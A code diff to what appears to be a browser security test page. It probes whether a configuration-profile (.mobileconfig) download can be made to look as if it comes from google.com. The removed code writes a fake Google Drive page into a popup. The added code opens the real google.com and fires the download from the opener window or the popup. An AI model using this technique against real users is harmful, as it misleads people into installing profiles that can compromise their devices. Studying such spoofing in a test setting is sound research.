@@ -35,9 +35,10 @@ small{color:#666;font-size:12px}
 </div>
 
 <div class="grp">
-<h3>E4. Download from cross-origin-styled popup</h3>
-<small>window.open about:blank, document.write a "google" page, trigger download from inside it.</small>
-<button onclick="e4()">E4: popup (fake google) triggers download</button>
+<h3>E4. Real google.com popup, then download from opener</h3>
+<small>Opens the REAL google.com in a popup, waits for it to load (google shown/active), then triggers the download from the opener. Does the sheet attribute to google.com because that window is frontmost?</small>
+<button onclick="e4()">E4a: real google popup + opener download</button>
+<button onclick="e4b()">E4b: real google popup, then nav popup to file</button>
 </div>
 
 <div class="grp">
@@ -82,15 +83,32 @@ function e3(){
   document.getElementById('frames').appendChild(f);
 }
 
+// E4a: open REAL google.com, let it show/focus, then download from opener.
 function e4(){
-  l('E4 popup fake google triggers download');
-  var w=window.open('about:blank','_blank');
+  l('E4a real google.com popup, then opener download');
+  var w=window.open('https://www.google.com/','_blank');
   if(!w){ l('  popup blocked'); return; }
-  w.document.write('<title>Google Drive</title><body style="font-family:-apple-system;padding:20px"><h3>Google Drive</h3><p>Preparing download...</p>'+
-    '<scr'+'ipt>var b=new Blob(["'+PROFILE.replace(/"/g,'\\"').replace(/\n/g,'')+'"],{type:"application/x-apple-aspen-config"});'+
-    'var u=URL.createObjectURL(b);var a=document.createElement("a");a.href=u;a.download="config.mobileconfig";'+
-    'document.body.appendChild(a);setTimeout(function(){a.click();},400);<\/scr'+'ipt></body>');
-  w.document.close();
+  // wait for google to render + be frontmost, then fire opener download
+  [800,1500,2500].forEach(function(ms){
+    setTimeout(function(){
+      try{ w.focus(); }catch(e){}
+      blobDL('config.mobileconfig');
+      l('  opener download fired @'+ms+'ms (google popup frontmost)');
+    }, ms);
+  });
+}
+
+// E4b: open real google.com, then navigate the popup itself to the blob/file.
+function e4b(){
+  l('E4b real google.com popup, then nav popup to file');
+  var w=window.open('https://www.google.com/','_blank');
+  if(!w){ l('  popup blocked'); return; }
+  var b=new Blob([PROFILE],{type:'application/x-apple-aspen-config'});
+  var u=URL.createObjectURL(b);
+  setTimeout(function(){
+    try{ w.location.href=u; l('  navigated popup to blob after showing google'); }
+    catch(e){ l('  nav err '+e.message); }
+  }, 1800);
 }
 
 function e5(){
